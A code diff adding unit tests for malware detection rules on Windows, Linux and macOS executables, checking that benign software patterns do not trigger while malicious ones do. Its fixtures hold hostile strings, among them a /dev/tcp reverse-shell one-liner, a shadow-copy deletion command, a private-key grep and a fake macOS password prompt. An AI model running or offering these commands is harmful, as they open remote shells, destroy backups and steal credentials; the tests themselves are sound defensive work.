@@ -198,3 +198,180 @@ test('HTML smuggling, VHD, JSE / VBE, Mirai: the real shapes', () => {
   assert.ok(fired(elf('table_lock_val\0table_unlock_val\0'), 'elf').has('ELF_Mirai_Config'));
   assert.ok(!fired(elf('table_init\0.arc\0.x86\0'), 'elf').has('ELF_Mirai_Config'));
 });
+
+// ── Native binaries ─────────────────────────────────────────────────────────
+// Strings in an executable are megabytes of unrelated text, so a rule there
+// has to name the whole construct. Each case is a benign shape measured on
+// real software (Sysinternals, MinGit, /usr/bin, Homebrew bottles).
+
+function pe(...strings) {
+  const head = new Uint8Array(256);
+  head.set([0x4D, 0x5A]);
+  head[0x3C] = 0x80;
+  head.set([0x50, 0x45, 0, 0], 0x80);
+  head.set(Buffer.from('This program cannot be run in DOS mode'), 0x4E);
+  return Uint8Array.from([...head, ...Buffer.from('\0' + strings.join('\0') + '\0', 'latin1')]);
+}
+function macho(...strings) {
+  const head = new Uint8Array(64);
+  head.set([0xCF, 0xFA, 0xED, 0xFE]);
+  return Uint8Array.from([...head, ...Buffer.from('\0' + strings.join('\0') + '\0', 'latin1')]);
+}
+const severityOf = (bytes, tag, name) => {
+  const hit = YaraEngine.scan(bytes, rules, { context: { formatTag: tag } }).find(r => r.ruleName === name);
+  return hit ? hit.meta.severity : null;
+};
+
+test('PE API rules: the technique, not one of its calls', () => {
+  // libcurl: encrypts and lists directories.
+  assert.ok(!fired(pe('CryptEncrypt', 'FindFirstFileA', 'FindNextFileA'), 'pe').has('PE_Ransomware_APIs'));
+  assert.equal(severityOf(pe('BCryptEncrypt', 'FindFirstFileW', 'FindNextFileW', 'vssadmin delete shadows /all /quiet'), 'pe', 'PE_Ransomware_APIs'), 'critical');
+
+  // Git Credential Manager: reads the user's own stored credentials.
+  assert.ok(!fired(pe('CredEnumerateW', 'CredReadW', 'CryptUnprotectData'), 'pe').has('PE_Credential_Theft_APIs'));
+  assert.equal(severityOf(pe('LsaRetrievePrivateData'), 'pe', 'PE_Credential_Theft_APIs'), 'medium');
+
+  // Every MSVC binary that looks up its parent process.
+  assert.ok(!fired(pe('IsDebuggerPresent', 'NtQueryInformationProcess', 'OutputDebugStringA'), 'pe').has('PE_Anti_Debug_Techniques'));
+  assert.ok(fired(pe('CheckRemoteDebuggerPresent', 'NtSetInformationThread', 'NtQueryInformationProcess'), 'pe').has('PE_Anti_Debug_Techniques'));
+
+  assert.ok(!fired(pe('GetProcAddress', 'LoadLibraryA', 'LoadLibraryW'), 'pe').has('PE_Dynamic_API_Resolution'));
+  assert.ok(fired(pe('LdrLoadDll', 'LdrGetProcedureAddress'), 'pe').has('PE_Dynamic_API_Resolution'));
+
+  // A debugger reads and writes another process without starting a thread in it.
+  assert.ok(!fired(pe('VirtualAllocEx', 'WriteProcessMemory', 'OpenProcess'), 'pe').has('PE_Process_Injection_APIs'));
+  assert.ok(fired(pe('VirtualAllocEx', 'WriteProcessMemory', 'CreateRemoteThread'), 'pe').has('PE_Process_Injection_APIs'));
+
+  // Cygwin's fork emulation is the full hollowing sequence: high, not certain.
+  assert.equal(severityOf(pe('CreateProcessW', 'NtUnmapViewOfSection', 'WriteProcessMemory', 'ResumeThread'), 'pe', 'PE_Process_Hollowing'), 'high');
+  assert.equal(severityOf(pe('RegSetValueExW', 'Software\\Microsoft\\Windows\\CurrentVersion\\Run'), 'pe', 'PE_Registry_Persistence'), 'low');
+});
+
+test('PE_Embedded_PE: a second image, not stray MZ bytes', () => {
+  const one = pe('MZ', 'PE', 'MZ again');
+  assert.ok(!fired(one, 'pe').has('PE_Embedded_PE'));
+  const two = Uint8Array.from([...pe('host'), ...pe('payload')]);
+  assert.ok(fired(two, 'pe').has('PE_Embedded_PE'));
+});
+
+test('ELF rules: section names, files and helpers that mean something', () => {
+  // Go binaries: COMPRESS, .protected, refs.packed.
+  assert.ok(!fired(elf(2, 'COMPRESSION', 'DECOMPRESS', 'visibility.protected', 'refs.packed-refs'), 'elf').has('ELF_Generic_Packer'));
+  assert.ok(fired(elf(2, '.text', '.packed', '.data'), 'elf').has('ELF_Generic_Packer'));
+
+  // The Go runtime names ptrace and reads /proc/self/status.
+  assert.ok(!fired(elf(2, 'ptrace', '/proc/self/status'), 'elf').has('ELF_Ptrace_AntiDebug'));
+  // procps prints every field of the status file.
+  assert.ok(!fired(elf(2, 'TracerPid', '/proc/self/status', 'VmRSS'), 'elf').has('ELF_Ptrace_AntiDebug'));
+  assert.ok(fired(elf(2, 'TracerPid', '/proc/self/status'), 'elf').has('ELF_Ptrace_AntiDebug'));
+
+  // busybox: crond, init and a login shell in one binary.
+  assert.ok(!fired(elf(2, '/var/spool/cron', 'crontab', '/etc/init.d/', '.profile'), 'elf').has('ELF_Persistence_Mechanism'));
+  assert.equal(severityOf(elf(2, '/etc/cron.d', '/etc/systemd/system', '.bashrc'), 'elf', 'ELF_Persistence_Mechanism'), 'medium');
+
+  // bpftrace carries the whole helper table.
+  assert.ok(!fired(elf(2, 'bpf_override_return', 'bpf_probe_write_user', 'bpf_skb_vlan_push', 'bpf_l3_csum_replace', 'bpf_clone_redirect'), 'elf').has('ELF_BPF_Rootkit'));
+
+  // /proc/self/exe plus the word "remove" is every program.
+  assert.ok(!fired(elf(2, '/proc/self/exe', 'unlink', 'remove'), 'elf').has('ELF_Self_Deletion'));
+});
+
+test('Embedded_ZIP_In_Non_Archive: a local file header, not the magic constant', () => {
+  const img = new Uint8Array(512);
+  img.set([0x89, 0x50, 0x4E, 0x47]);
+  // `cmp eax, 0x04034b50` followed by more code.
+  img.set([0x50, 0x4B, 0x03, 0x04, 0x0F, 0x85, 0xCB, 0x00, 0x00, 0x00, 0x48, 0x8B], 100);
+  assert.ok(!fired(img, 'image').has('Embedded_ZIP_In_Non_Archive'));
+  assert.ok(!fired(Uint8Array.from([...elf(2, 'x'), ...img.subarray(100, 140)]), 'elf').has('Embedded_ZIP_In_Non_Archive'));
+  // version 20, no flags, deflate, 9-byte name.
+  const hdr = new Uint8Array(40);
+  hdr.set([0x50, 0x4B, 0x03, 0x04, 20, 0, 0, 0, 8, 0]);
+  hdr[26] = 9;
+  hdr.set(Buffer.from('a/b/c.txt'), 30);
+  img.set(hdr, 300);
+  assert.ok(fired(img, 'image').has('Embedded_ZIP_In_Non_Archive'));
+  // A ZIP container is members all the way down.
+  assert.ok(!fired(Uint8Array.from([...hdr, ...hdr]), 'docx').has('Embedded_ZIP_In_Non_Archive'));
+});
+
+test('private keys: a parser names the header, a key has a body', () => {
+  const header = '-----BEGIN OPENSSH PRIVATE KEY-----\n';
+  const key = header + 'b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW\n';
+  // ssh, ssh-keygen, libssh2: the marker constant and nothing after it.
+  for (const bin of [elf(2, header), pe(header), macho(header)]) {
+    const tag = bin[0] === 0x7F ? 'elf' : bin[0] === 0x4D ? 'pe' : 'macho';
+    const hits = fired(bin, tag);
+    assert.ok(!hits.has('SSH_Private_Key_Reference'), tag);
+    assert.ok(!hits.has('Private_Key_Embedded_In_Binary'), tag);
+  }
+  assert.ok(fired(elf(2, key), 'elf').has('Private_Key_Embedded_In_Binary'));
+  assert.ok(fired(elf(2, '-----BEGIN RSA PRIVATE KEY-----\nProc-Type: 4,ENCRYPTED\nDEK-Info: AES-128-CBC,00\n'), 'elf').has('Private_Key_Embedded_In_Binary'));
+  // Text files keep the loose rule: a script that greps for keys is a finding.
+  assert.ok(fired('grep -r "-----BEGIN RSA PRIVATE KEY-----" /home', 'bash').has('SSH_Private_Key_Reference'));
+  assert.ok(!fired(key, 'plaintext').has('Private_Key_Embedded_In_Binary'));
+});
+
+test('generic rules on executables: vault files by path, no script heuristics', () => {
+  // fish completions and chezmoi name password managers they integrate with.
+  assert.ok(!fired(macho('KeePassXC', 'Dashlane', 'keeper', 'database.kdbx'), 'macho').has('PasswordManager_DB_Reference'));
+  assert.ok(fired(macho('%APPDATA%\\Bitwarden\\data.json', 'passwords.kdbx'), 'macho').has('PasswordManager_DB_Reference'));
+  assert.ok(fired('copy "%LOCALAPPDATA%\\NordPass" out', 'bat').has('PasswordManager_DB_Reference'));
+  // A Go binary: unicode tables next to the words Function( and IEX.
+  const go = elf(2, '\\u0041'.repeat(20), 'Function(', 'IEX');
+  assert.ok(!fired(go, 'elf').has('Unicode_Escape_Obfuscation'));
+  assert.ok(fired('var s = "' + '\\u0041'.repeat(20) + '"; eval(s);', 'js').has('Unicode_Escape_Obfuscation'));
+});
+
+test('Mach-O rules: constructs, on Mach-O files only', () => {
+  // Every Go program: the syscall package imports all of these.
+  const goish = macho('_socket', '_connect', '_dup2', '_execve', '_accept', '_listen', '/bin/sh');
+  assert.ok(!fired(goish, 'macho').has('MachO_Reverse_Shell'));
+  const shell = macho('_socket', '_connect', '_dup2', '_execve', '/bin/sh');
+  assert.equal(severityOf(shell, 'macho', 'MachO_Reverse_Shell'), 'high');
+  // The same imports in a multi-megabyte program are unrelated features.
+  assert.ok(!fired(Uint8Array.from([...shell, ...new Uint8Array(300 * 1024)]), 'macho').has('MachO_Reverse_Shell'));
+  assert.ok(fired(macho('bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'), 'macho').has('MachO_Reverse_Shell'));
+
+  // A base58-looking run of letters is not a wallet, and not a miner.
+  assert.ok(!fired(macho('1BvBMSEYstWetqTFn5Au4m4GFg7xJaNVN2', 'hashrate'), 'macho').has('MachO_Cryptominer'));
+  assert.ok(fired(macho('stratum+tcp://pool.example:3333', 'xmrig'), 'macho').has('MachO_Cryptominer'));
+
+  // aws-vault: Keychain API, the login keychain, and the words Chrome / Cookies.
+  assert.ok(!fired(macho('SecItemCopyMatching', 'login.keychain', 'Chrome', 'Cookies'), 'macho').has('MachO_Atomic_Stealer_Keychain'));
+  assert.equal(severityOf(macho('login.keychain-db', 'Login Data', 'Cookies.binarycookies', 'key4.db', '/Exodus/'), 'macho', 'MachO_Atomic_Stealer_Keychain'), 'critical');
+
+  // An MFA prompt is a dialog; a stealer hides the answer and tests it.
+  const mfa = macho('osascript', 'display dialog "Enter MFA code" default answer ""', 'password');
+  assert.ok(!fired(mfa, 'macho').has('MachO_AMOS_Credential_Prompt'));
+  assert.ok(!fired(mfa, 'macho').has('MachO_Osascript_Password_Prompt'));
+  const amos = macho('osascript', 'display dialog "macOS needs your password" default answer "" with hidden answer', 'dscl . authonly');
+  assert.equal(severityOf(amos, 'macho', 'MachO_AMOS_Credential_Prompt'), 'critical');
+  assert.equal(severityOf(amos, 'macho', 'MachO_Osascript_Password_Prompt'), 'high');
+
+  // A shell that lists launchctl completions is not installing an agent.
+  assert.ok(!fired(macho('~/Library/LaunchAgents', 'KeepAlive', '.plist'), 'macho').has('MachO_Persistence_LaunchAgent'));
+  assert.ok(fired(macho('/Library/LaunchAgents/com.x.plist', '<key>RunAtLoad</key>', '<key>ProgramArguments</key>'), 'macho').has('MachO_Persistence_LaunchAgent'));
+
+  assert.equal(severityOf(macho('DYLD_INSERT_LIBRARIES'), 'macho', 'MachO_Dylib_Hijack'), 'low');
+  assert.equal(severityOf(macho('AVCaptureSession', 'AVCaptureDeviceInput'), 'macho', 'MachO_Camera_Microphone'), 'low');
+  assert.ok(fired(macho('/Library/Application Support/com.apple.TCC/TCC.db'), 'macho').has('MachO_TCC_Database_Access'));
+  assert.ok(!fired(macho('_ptrace', '_sysctl', '\x1f\0\0\0'), 'macho').has('MachO_Anti_Debug'));
+
+  // Mach-O rules do not run on other formats.
+  assert.ok(!fired(elf(2, 'stratum+tcp://pool.example:3333', 'xmrig', 'DYLD_INSERT_LIBRARIES'), 'elf').has('MachO_Cryptominer'));
+});
+
+test('MachO_Encrypted_Binary: cryptid decides', () => {
+  const build = cryptid => {
+    const b = new Uint8Array(256);
+    b.set([0xCF, 0xFA, 0xED, 0xFE]);
+    new DataView(b.buffer).setUint32(64, 0x2C, true);   // LC_ENCRYPTION_INFO_64
+    new DataView(b.buffer).setUint32(68, 0x18, true);
+    new DataView(b.buffer).setUint32(72, 0x4000, true); // cryptoff
+    new DataView(b.buffer).setUint32(76, 0x8000, true); // cryptsize
+    new DataView(b.buffer).setUint32(80, cryptid, true);
+    return b;
+  };
+  assert.ok(!fired(build(0), 'macho').has('MachO_Encrypted_Binary'));
+  assert.ok(fired(build(1), 'macho').has('MachO_Encrypted_Binary'));
+});
